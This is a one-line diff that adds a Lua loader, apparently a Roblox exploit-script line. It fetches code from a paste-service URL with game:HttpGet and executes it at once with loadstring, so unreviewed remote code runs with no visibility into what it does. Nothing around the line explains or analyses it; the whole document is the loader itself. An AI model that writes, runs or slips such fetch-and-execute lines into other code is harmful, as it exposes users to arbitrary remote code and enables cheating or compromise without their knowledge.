@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/L9Md6hvvalS9MhqF/raw", true))()
